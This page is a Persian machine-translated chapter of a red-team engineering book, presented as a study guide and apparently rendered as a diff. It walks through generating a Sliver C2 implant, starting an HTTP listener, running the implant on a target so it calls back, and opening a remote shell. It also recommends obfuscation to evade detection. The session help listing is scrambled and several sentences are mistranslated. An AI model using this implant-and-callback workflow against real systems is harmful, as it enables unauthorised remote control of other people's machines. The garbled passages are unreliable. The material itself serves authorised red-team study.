+<p>وضعیت اپراتور</p>
+<p>3ndG4me آنلاین</p>
+<h2 id="sec-8">دریافت پاسخ به تماس با Sliver C2</h2>
+<p>به عنوان یک کاربر چند نفره، می توانید همان دستوراتی را که به عنوان کاربر مستقیم سرور انجام می دادید، اجرا کنید. بیایید به سرعت یک باینری تولید کنیم و سپس آن را روی یکی از ماشین های مجازی لینوکس یا یکی از سرورهای لینوکس اضافی در محیط AWS خود اجرا کنیم:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">sliver &gt;
+
+[*] Generating new linux/amd64 Sliver binary
+[!] Symbol obfuscation is disabled
+[*] Build completed in 00:00:16
+[*] Sliver binary saved to: /Users/caseyerdmann/Desktop/TIGHT_RASPBERRY</code></pre></div>
+<p>این دستور یک بار تولید می کند که از طریق HTTP متصل می شود. Sliver C2 از پروتکل های دیگری از جمله Mutual-TLS و DNS پشتیبانی می کند که هر کدام مزایای خاص خود را دارند. بارهای HTTP و HTTPS در Sliver مشابه بارهای HTTP و HTTPS در سایر چارچوب های C2 کار می کنند. این محموله در سیستم محلی شما ذخیره می شود زیرا شما آن را از مشتری خود به عنوان یک کاربر چند نفره تولید کرده اید.</p>
+<p>در این مثال، شما باینری را بدون ابهام ایجاد کرده‌اید، این کار را فقط در صورتی که روی سیستمی با منابع کم اجرا می‌کنید، باید انجام دهید. در غیر این صورت، شما همیشه یک بار مبهم جدید می خواهید تا شانس شما را برای گیر افتادن هنگام نوشتن روی دیسک یا اجرای محموله کاهش دهد.</p>
+<ul><li><span class="li-text">اکنون می‌توانید شنونده‌ای را که ایمپلنت با آن تماس می‌گیرد، شروع کنید</span></li></ul>
+<p>به شرح زیر است:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">sliver &gt;
+[*] Starting HTTP :80 listener ...
+[*] Successfully started job #2</code></pre></div>
+<p>باینری ایمپلنت را به سیستم مورد نظر خود منتقل کرده و اجرا کنید:</p>
+<p>ubuntu@ip-172-31-16-147:~$ ls TIGHT_RASPBERRY</p>
+<p>ubuntu@ip-172-31-16-147:~$./TIGHT_RASPBERRY</p>
+<ul><li><span class="li-text">برای مشاهده پاسخ در Sliver به سرور C2 خود برگردید:</span></li></ul>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">[*] Session #1 TIGHT_RASPBERRY - 3.23.94.74:48226 (ip-172-31-16-147) -
+linux/amd64
+sliver &gt;
+
+[*] Active sliver TIGHT_RASPBERRY (1)
+sliver (TIGHT_RASPBERRY) &gt;</code></pre></div>
+<p>شما باید یک تماس با موفقیت دریافت کنید و اکنون می توانید از جلسه فرمان خود استفاده کنید. هر کاربر دیگری که با آن کار می کنید نیز می تواند به سرور C2 متصل شود و با این جلسه تعامل داشته باشد و به تیم شما اجازه دهد تا سناریوهای حمله پیچیده تری را انجام دهد. در طول یک جلسه فعال، راهنما در حال اجرا طیف کاملی از قابلیت‌هایی را نشان می‌دهد که تیم شما می‌تواند از آنها استفاده کند:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">sliver (TIGHT_RASPBERRY) &gt;
+Sliver:
+=======</code></pre></div>
+<p>ارسال فایل به stdout تغییر دایرکتوری chmod تغییر مجوزهای یک فایل یا دایرکتوری chown تغییر مالک در یک فایل یا دایرکتوری chtimes تغییر زمان دسترسی و اصلاح روی یک فایل (timestomp) بستن یک جلسه تعاملی بدون از بین بردن فرآیند از راه دور دانلود دانلود فایل دانلود یک برنامه برنامه را در سیستم راه دور اجرا کنید. برنامه های افزودنی getgid دریافت فرآیند جلسه GID getpid دریافت جلسه pid getuid دریافت فرآیند جلسه UID ifconfig مشاهده اطلاعات تنظیمات رابط شبکه دریافت اطلاعات درباره جلسه وظیفه یک چراغ برای باز کردن یک جلسه تعاملی (فقط Beacon) kill تعاملی کشتن جلسه ls فهرست فهرست فهرست فعلی</p>
+<p>اسکرین شات گرفتن پوسته اسکرین شات شروع یک پوسته تعاملی رمزگذار پوسته کد باینری چند شکلی (J]) shikata-ga-nai</p>
+<p>sideload بارگذاری و اجرای یک شی مشترک (کتابخانه مشترک/DLL) در یک</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">remote process</code></pre></div>
+<p>socks5 درون باند SOCKS5 Proxy ssh اجرای یک دستور SSH روی یک میزبان راه دور خاتمه دادن به یک فرآیند در سیستم راه دور آپلود بارگذاری یک فایل whoami دریافت متن اجرای کاربر جلسه</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">sliver (TIGHT_RASPBERRY) &gt;
+
+? This action is bad OPSEC, are you an adult?
+[*] Opening shell tunnel (EOF to exit) ...
+To run a command as administrator (user "root"), use "sudo &lt;command&gt;".
+See "man sudo_root" for details.</code></pre></div>
+<p>ubuntu@ip-172-31-16-147: ~$ ID</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">uid=1000(ubuntu) gid=1000(ubuntu)
+groups=1000(ubuntu),4(adm),20(dialout),24(cdrom),25(floppy),
+27(sudo)</code></pre></div>
+<p>شما همچنین می توانید به یک پوسته دستور معمولی رها کنید و دستورات را از آنجا اجرا کنید. انجام این کار ممکن است مصنوعاتی ایجاد کند که امنیت عملیاتی را به خطر می اندازد، بنابراین با احتیاط ادامه دهید. شما از نظر تشخیص تنها هستید.</p>
+<p>سایر کیت های ابزار چند کاربره C2</p>
+<p>اگر به ابزاری برای عملیات تیم چند کاربره در امنیت تهاجمی نیاز دارید، هم تیم سرور و هم Sliver C2 گزینه‌های فوق‌العاده‌ای هستند، اما تنها آنها نیستند. پروژه Starkiller Empire (https://github.com/BCSECURITY/Starkiller) یک Cobalt Strike-مانند وب ظاهری برای Empire API ارائه می‌کند که امکان تعامل چند کاربره را نیز فراهم می‌کند. Covenant (https://github.com/cobbr/Covenant)، یک فریمورک C2 با قابلیت‌های مشابه Empire، دارای قابلیت‌های چند کاربره با طراحی است. و اگر به دنبال یک کیت ابزار هستید که به شما امکان می دهد مهارت های توسعه OST جدید خود را پیاده سازی کنید و از عملکرد چند کاربره پشتیبانی کند،</p>
+<p>به Lupo C2 (https://github.com/InjectionSoftwareandSecurityLLC/lupo) که بهترین ویژگی های Starkiller و Sliver را در سرور چند کاربره WolfPack خود ترکیب می کند، نگاه نکنید. رویکرد مبتنی بر API Lupo به شما این امکان را می دهد که ایمپلنت های سفارشی را در حین همکاری با تیم خود از طریق چت و گزارش عملیاتی ادغام کنید.</p>
+<p>هر یک از این ابزارها برای انجام عملیات های امنیتی تهاجمی در مقیاس کامل انتخاب عالی خواهد بود. مثل همیشه، انتخاب شما باید در درجه اول بر اساس تعامل خاص شما باشد</p>
+<p>نتیجه گیری</p>
+<p>با تجربه و مهارت هایی که در طول این کتاب به دست آورده اید، باید به خوبی آماده باشید تا در هر کیت ابزاری که ترجیح می دهید فرو بروید. اگر احساس می‌کنید گیر کرده‌اید، به مستندات مراجعه کنید، اما به یاد داشته باشید که با وجود تفاوت‌های ظریف، اصول اساسی در هر سناریویی که تمرین کرده‌اید یکسان است.</p>
+<p>حالا برو جلو و پوسته بگیر!</p>
+</div>
+
+        
+        <aside class="realworld reveal" aria-label="نمونهٔ واقعی">
+          <span class="rw-kicker"><i></i> REAL-WORLD EXAMPLE / نمونهٔ واقعی</span>
+          <h3>Cobalt Strike teamserver و Sliver Multiplayer</h3>
+          <p>در عملیات تیم‌سرخ واقعی چند اپراتور هم‌زمان روی یک سرور C2 کار می‌کنند: Cobalt Strike teamserver نشست‌های Beacon را به اشتراک می‌گذارد و Armitage به‌عنوان کلاینت گرافیکی امکان مدیریت آن‌ها را می‌دهد. Sliver C2 هم حالت چندنفره و مدیریت اپراتورها را در نسخه‌های جدیدتر ارائه کرده و جایگزینی متن‌باز برای همین نیاز است.</p>
+          <p class="rw-takeaway"><b>درس کلیدی:</b> C2 چندنفره یعنی کنترل دسترسی، ثبت لاگ و هماهنگی عملیات؛ همان‌قدر که قابلیت فنی مهم است، نظم عملیاتی هم مهم است.</p>
+          <div class="tag-row" aria-label="برچسب‌ها"><span>Cobalt Strike</span><span>teamserver</span><span>Sliver</span><span>Multiplayer</span></div>
+        </aside>
+        
+        <section class="page-gloss reveal" aria-labelledby="page-gloss-title">
+          <div class="page-gloss-head">
+            <div>
+              <span class="mini-kicker">GLOSSARY / واژه‌نامهٔ همین صفحه</span>
+              <h2 id="page-gloss-title">اصطلاح‌های فنی این بخش</h2>
+            </div>
+            <a href="../resources.html#glossary">واژه‌نامهٔ کامل ۶۱ اصطلاحی ←</a>
+          </div>
+          <dl class="page-gloss-grid"><div class="page-gloss-item"><dt>Cobalt Strike <code lang="en" dir="ltr">Cobalt Strike</code></dt><dd>پلتفرم تجاری شبیه‌سازی مهاجم با teamserver و Beacon؛ در فصل ۱۱ برای C2 چندنفره و اشتراک نشست‌ها معرفی می‌شود.</dd></div><div class="page-gloss-item"><dt>سرور تیم <code lang="en" dir="ltr">teamserver</code></dt><dd>ابزار خط فرمان Cobalt Strike که سرور C2 را اجرا می‌کند و چند اپراتور می‌توانند از طریق Armitage یا کلاینت Cobalt Strike به آن وصل شوند.</dd></div><div class="page-gloss-item"><dt>Armitage <code lang="en" dir="ltr">Armitage</code></dt><dd>رابط گرافیکی برای Metasploit و teamserver که همکاری چند اپراتور و مدیریت نشست‌ها را ساده می‌کند.</dd></div><div class="page-gloss-item"><dt>Sliver C2 <code lang="en" dir="ltr">Sliver C2</code></dt><dd>چارچوب C2 متن‌باز نوشته‌شده با Go که از حالت چندنفره، Implantهای چندسکویی و پروتکل‌های متعدد پشتیبانی می‌کند.</dd></div><div class="page-gloss-item"><dt>فرمان و کنترل <code lang="en" dir="ltr">Command and Control (C2)</code></dt><dd>مجموعه‌ای از ابزارها و زیرساخت‌ها برای فرستادن دستور به سیستم‌های تحت کنترل و دریافت داده از آن‌ها؛ شامل سرور C2، کد Implant و کانال ارتباطی است.</dd></div><div class="page-gloss-item"><dt>شنودگر (Listener) <code lang="en" dir="ltr">Listener</code></dt><dd>سرویس یا ماژولی روی سرور C2 که منتظر اتصال ورودی از Implant است و پورت و پروتکل مشخصی را گوش می‌دهد.</dd></div></dl>
+          <p class="page-gloss-note">توضیح‌ها خلاصه و آموزشی‌اند؛ معادل انگلیسی برای جست‌وجو و ارجاع به متن اصلی آمده است.</p>
+        </section>
+        
+        
+    <aside class="credit-box reveal" aria-label="اعتبار ترجمه">
+      <div class="credit-mark"><svg class="rte-mark" viewBox="0 0 32 32" fill="none" aria-hidden="true"><path d="M16 3.5 5.8 7.6v6.9c0 6 4.6 10.6 10.2 12.8 5.6-2.2 10.2-6.8 10.2-12.8V7.6z" stroke="currentColor" stroke-width="2" stroke-linejoin="round"/><path d="m12 11.5 4.5 4.5-4.5 4.5M17 20.5h3.5" stroke="currentColor" stroke-width="2.1" stroke-linecap="round" stroke-linejoin="round"/></svg></div>
+      <div>
+        <span class="mini-kicker">CREDIT / اعتبار ترجمه</span>
+        <h2>ترجمهٔ فارسی با ذکر نام نویسنده</h2>
+        <p>نویسندهٔ کتاب <b lang="en" dir="ltr">Casey Erdmann</b> است. این ترجمه با کمک ابزارهای ترجمهٔ ماشینی و بدون ویرایش کامل انسانی تهیه شده است؛ حق نشر اثر اصلی، جلد و مطالب آن از آنِ نویسنده و ناشر است.</p>
+      </div>
+    </aside>
+        <nav class="pager reveal" aria-label="بخش قبلی و بعدی ترجمه"><a class="pager-link pager-prev" href="ch10.html"><span class="pager-dir"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M5 12h14M13 6l6 6-6 6"/></svg> قبلی</span><b>فصل ۱۰ · حملهٔ فیشینگ با تغییردهنده‌های C2</b><small lang="en" dir="ltr">Chapter 10 · Phishing Attack with C2 Redirectors</small></a><a class="pager-link pager-next" href="resources.html"><span class="pager-dir">بعدی <svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M19 12H5M11 6l-6 6 6 6"/></svg></span><b>منابع</b><small lang="en" dir="ltr">Resources</small></a></nav>
+      </article>
+    </div>
+    
+  </main>
+
+  <footer class="site-foot">
+    <div class="container foot-grid">
+      <div class="foot-brand">
+        <a class="brand" href="../index.html">
+          <span class="brand-mark"><svg class="rte-mark" viewBox="0 0 32 32" fill="none" aria-hidden="true"><path d="M16 3.5 5.8 7.6v6.9c0 6 4.6 10.6 10.2 12.8 5.6-2.2 10.2-6.8 10.2-12.8V7.6z" stroke="currentColor" stroke-width="2" stroke-linejoin="round"/><path d="m12 11.5 4.5 4.5-4.5 4.5M17 20.5h3.5" stroke="currentColor" stroke-width="2.1" stroke-linecap="round" stroke-linejoin="round"/></svg></span>
+          <span class="brand-text"><b>مهندسی تیم سرخ</b><small lang="en" dir="ltr">TRANSLATION &amp; STUDY GUIDE</small></span>
+        </a>
+        <p>ترجمهٔ فارسی و راهنمای مطالعهٔ کتاب <span lang="en" dir="ltr">Red Team Engineering: The Art of Building Offensive Tools and Infrastructure</span> نوشتهٔ <span lang="en" dir="ltr">Casey Erdmann</span>. این ترجمه با کمک ترجمهٔ ماشینی و بدون ویرایش کامل انسانی تهیه شده و حق نشر اثر اصلی از آنِ نویسنده و ناشر است. آزمایشگاه‌ها شبیه‌سازی آفلاین و ساختگی‌اند و هیچ زیرساخت یا هدف واقعی در آن‌ها وجود ندارد.</p>
+      </div>
+      <div class="foot-col">
+        <h3>مسیرهای کتاب</h3>
+        <a href="../index.html">خانهٔ کتاب</a>
+        <a href="../translation/index.html">ترجمهٔ کامل کتاب</a>
+        <a href="../index.html#roadmap">نقشهٔ راه سه بخش + پیش‌درآمد</a>
+        <a href="../labs.html">۸ آزمایشگاه تعاملی</a>
+        <a href="../resources.html">منابع و واژه‌نامه</a>
+      </div>
+      <div class="foot-col">
+        <h3>یادآوری</h3>
+        <p class="foot-note">نویسندهٔ کتاب <span lang="en" dir="ltr">Casey Erdmann</span> است. آنچه در این سایت می‌خوانی ترجمهٔ فارسی با کمک ابزارهای ترجمهٔ ماشینی تهیه شده است. همهٔ ابزارها و تکنیک‌های کتاب فقط در ارزیابی‌های مجاز، آزمایشگاه‌های ایزوله و با هماهنگی کتبی و قانونی به کار می‌روند. آزمایشگاه‌های این سایت ساختگی و آفلاین‌اند.</p>
+        <a class="foot-lib" href="../../../index.html"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20v3H6.5A2.5 2.5 0 0 1 4 20.5Z"/></svg> کتابخانهٔ gray-deer</a>
+      </div>
+    </div>
+    <div class="container foot-bottom">
+      <span>© ۲۰۲۶ gray-deer · ترجمهٔ فارسی برای مطالعهٔ آموزشی · یادگیری مسئولانه</span>
+      <span class="foot-signal"><i></i> OFFLINE · SYNTHETIC LABS ONLY</span>
+    </div>
+  </footer>
+
+  <script src="../assets/js/app.js" defer></script>
+</body>
+</html>
